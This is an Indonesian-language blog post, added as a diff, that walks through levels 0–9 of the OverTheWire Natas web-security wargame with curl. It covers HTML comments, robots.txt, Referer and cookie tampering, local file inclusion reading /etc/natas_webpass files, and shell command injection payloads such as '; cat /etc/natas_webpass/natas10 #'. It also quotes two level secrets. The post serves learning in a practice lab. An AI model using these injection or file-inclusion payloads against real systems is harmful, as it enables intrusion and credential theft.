@@ -1,0 +1,212 @@
+---
+logId: "LOG #002"
+title: "OverTheWire Natas: Catatan & Walkthrough Level 0–9"
+subtitle: "Rangkuman eksplorasi 10 level pertama tantangan web security OverTheWire Natas menggunakan curl — mulai dari HTML comment hingga command injection."
+date: "2026-12-30"
+readTime: "6 min read"
+tags: ["Security", "OverTheWire", "Natas", "curl"]
+wavelength: "488 nm"
+featured: true
+---
+
+Ini adalah lanjutan dari catatan sebelumnya tentang mulai belajar dasar *security engineering* lewat [OverTheWire Natas](https://overthewire.org/wargames/natas/). Di bawah ini saya merapikan catatan pengerjaan 10 level pertama (**Level 0 sampai Level 9**), lengkap dengan perintah `curl` yang saya pakai dan celah keamanan yang dipelajari di setiap level.
+
+> Untuk menjaga keseruan tantangan, password asli tidak saya tulis langsung di sini — cukup ganti `<password>` dengan password yang didapat dari level sebelumnya.
+
+## Level 0 — Membaca HTML Source
+
+- **URL:** `http://natas0.natas.labs.overthewire.org`
+- **Celah:** Informasi sensitif ditinggalkan di dalam komentar HTML.
+
+Dengan mengakses halaman utama menggunakan `curl`, kita langsung melihat seluruh HTML mentahnya tanpa perlu membuka *Inspect Element*:
+
+```bash
+curl -u natas0:natas0 http://natas0.natas.labs.overthewire.org
+```
+
+Di dalam `<div id="content">`, password untuk `natas1` ternyata tersimpan langsung di komentar HTML (`<!-- The password for natas1 is ... -->`).
+
+## Level 1 — Klik Kanan Diblokir
+
+- **URL:** `http://natas1.natas.labs.overthewire.org`
+- **Celah:** Proteksi *client-side* (memblokir klik kanan di browser) tidak melindungi *source code*.
+
+Di browser, klik kanan pada halaman ini diblokir. Namun karena kita memakai `curl`, pembatasan JavaScript di sisi klien sama sekali tidak berpengaruh:
+
+```bash
+curl -u natas1:<password> http://natas1.natas.labs.overthewire.org
+```
+
+Password untuk `natas2` kembali ditemukan di dalam komentar HTML.
+
+## Level 2 — Directory Listing & File Terbuka
+
+- **URL:** `http://natas2.natas.labs.overthewire.org`
+- **Celah:** *Directory indexing* aktif dan file sensitif (`users.txt`) diletakkan di direktori publik.
+
+Dari respon HTML awal, ada petunjuk tag gambar yang mengarah ke folder `/files/`:
+
+```html
+<img src="files/pixel.png">
+```
+
+Saat folder `/files/` diakses, terlihat file `users.txt` yang berisi daftar kredensial, termasuk password untuk `natas3`:
+
+```bash
+curl -u natas2:<password> http://natas2.natas.labs.overthewire.org/files/users.txt
+```
+
+## Level 3 — Petunjuk dari `robots.txt`
+
+- **URL:** `http://natas3.natas.labs.overthewire.org`
+- **Celah:** Mengandalkan `robots.txt` untuk "menyembunyikan" direktori rahasia.
+
+Halaman utama menyisipkan komentar: *"Not even Google will find it this time..."* — ini petunjuk klasik menuju `/robots.txt`:
+
+```bash
+curl -u natas3:<password> http://natas3.natas.labs.overthewire.org/robots.txt
+```
+
+Isinya justru membocorkan lokasi direktori rahasia:
+
+```text
+User-agent: *
+Disallow: /s3cr3t/
+```
+
+Tinggal kita cek isi direktori tersebut dan baca `users.txt` untuk mendapatkan password `natas4`:
+
+```bash
+curl -u natas3:<password> http://natas3.natas.labs.overthewire.org/s3cr3t/users.txt
+```
+
+## Level 4 — Manipulasi HTTP Header `Referer`
+
+- **URL:** `http://natas4.natas.labs.overthewire.org`
+- **Celah:** Otorisasi hanya memeriksa header `Referer` yang sepenuhnya bisa dipalsukan oleh klien.
+
+Respon awal memberi tahu bahwa pengguna hanya diizinkan datang dari `http://natas5.natas.labs.overthewire.org/`. Di `curl`, kita cukup menambahkan flag `-e` (atau `--referer`):
+
+```bash
+curl -u natas4:<password> \
+  -e http://natas5.natas.labs.overthewire.org/ \
+  http://natas4.natas.labs.overthewire.org
+```
+
+Server langsung merespon *Access granted* beserta password untuk `natas5`.
+
+## Level 5 — Manipulasi Cookie
+
+- **URL:** `http://natas5.natas.labs.overthewire.org`
+- **Celah:** Status autentikasi disimpan mentah di cookie klien (`loggedin=0`) tanpa tanda tangan atau validasi sesi di server.
+
+Dengan menambahkan `-v` pada `curl`, kita bisa melihat header respon `Set-Cookie: loggedin=0`. Kita cukup mengirim ulang request dengan mengubah nilai cookie menjadi `1` lewat flag `-b`:
+
+```bash
+curl -u natas5:<password> \
+  -b "loggedin=1" \
+  http://natas5.natas.labs.overthewire.org
+```
+
+## Level 6 — File Include (`.inc`) Bisa Diakses Publik
+
+- **URL:** `http://natas6.natas.labs.overthewire.org`
+- **Celah:** File PHP dengan ekstensi `.inc` tidak dieksekusi sebagai script PHP oleh web server, sehingga isinya bisa dibaca langsung sebagai teks biasa.
+
+Halaman ini menyediakan tautan `index-source.html` yang memperlihatkan logika server:
+
+```php
+include "includes/secret.inc";
+
+if (array_key_exists("submit", $_POST)) {
+    if ($secret == $_POST['secret']) {
+        print "Access granted. The password for natas7 is <censored>";
+    }
+}
+```
+
+Kita ambil isi `includes/secret.inc` untuk melihat nilai `$secret`, lalu kirimkan lewat POST request:
+
+```bash
+curl -u natas6:<password> http://natas6.natas.labs.overthewire.org/includes/secret.inc
+
+curl -u natas6:<password> \
+  -d "secret=FOEIUWGHFEEUHOFUOIU&submit=Submit" \
+  http://natas6.natas.labs.overthewire.org
+```
+
+## Level 7 — Local File Inclusion (LFI)
+
+- **URL:** `http://natas7.natas.labs.overthewire.org`
+- **Celah:** Parameter query `page` langsung dipakai untuk memuat file di server tanpa sanitasi (*path traversal / LFI*).
+
+Di HTML halaman utama terdapat tautan `index.php?page=home` dan petunjuk:
+
+```html
+<!-- hint: password for webuser natas8 is in /etc/natas_webpass/natas8 -->
+```
+
+Karena parameter `page` tidak dibatasi, kita bisa langsung meminta path file password tersebut:
+
+```bash
+curl -u natas7:<password> \
+  "http://natas7.natas.labs.overthewire.org/index.php?page=/etc/natas_webpass/natas8"
+```
+
+## Level 8 — Encoding Bukan Enkripsi
+
+- **URL:** `http://natas8.natas.labs.overthewire.org`
+- **Celah:** *Security through obscurity* — rahasia hanya di-*encode* dengan fungsi yang mudah dibalik.
+
+Dari `index-source.html`, fungsi validasinya terlihat seperti ini:
+
+```php
+$encodedSecret = "3d3d516343746d4d6d6c315669563362";
+
+function encodeSecret($secret) {
+    return bin2hex(strrev(base64_encode($secret)));
+}
+```
+
+Kita cukup membalik urutan transformasinya satu per satu:
+
+1. `hex2bin("3d3d516343746d4d6d6c315669563362")` menghasilkan `==QcCtmMml1ViV3b`
+2. `strrev("==QcCtmMml1ViV3b")` menghasilkan `b3ViV1lmMmtCcQ==`
+3. `base64_decode("b3ViV1lmMmtCcQ==")` menghasilkan `oubWYf2kBq`
+
+Lalu kirim secret tersebut lewat POST:
+
+```bash
+curl -u natas8:<password> \
+  -d "secret=oubWYf2kBq&submit=submit" \
+  http://natas8.natas.labs.overthewire.org
+```
+
+## Level 9 — OS Command Injection
+
+- **URL:** `http://natas9.natas.labs.overthewire.org`
+- **Celah:** Input pengguna (`needle`) langsung disisipkan ke perintah shell `passthru("grep -i $key dictionary.txt")` tanpa escaping.
+
+Dari `index-source.html`:
+
+```php
+if ($key != "") {
+    passthru("grep -i $key dictionary.txt");
+}
+```
+
+Karena input langsung dieksekusi di shell, kita bisa menyisipkan argumen tambahan, pipe `|`, dan tanda komentar `#` (untuk mengabaikan `dictionary.txt` di belakangnya) agar bisa membaca file password `natas10` di `/etc/natas_webpass/natas10`:
+
+```bash
+curl -u natas9:<password> \
+  -d "needle=-r . /etc/ | grep natas10 #" \
+  http://natas9.natas.labs.overthewire.org
+```
+
+Atau lebih ringkas lagi dengan langsung mengarahkan ke path file target: `needle=; cat /etc/natas_webpass/natas10 #`.
+
+## Penutup & Langkah Selanjutnya
+
+Dari 10 level pertama ini saja, banyak pola kesalahan klasik web development yang langsung terasa nyata — mulai dari menaruh informasi di komentar HTML, mengandalkan header/cookie klien, hingga menyisipkan input mentah ke *file path* atau *shell command*.
+
+Tantangan berikutnya adalah **Level 10**, di mana server mulai menambahkan filter terhadap karakter tertentu pada input `needle`. Catatan lanjutannya akan saya tulis setelah berhasil melewatinya!
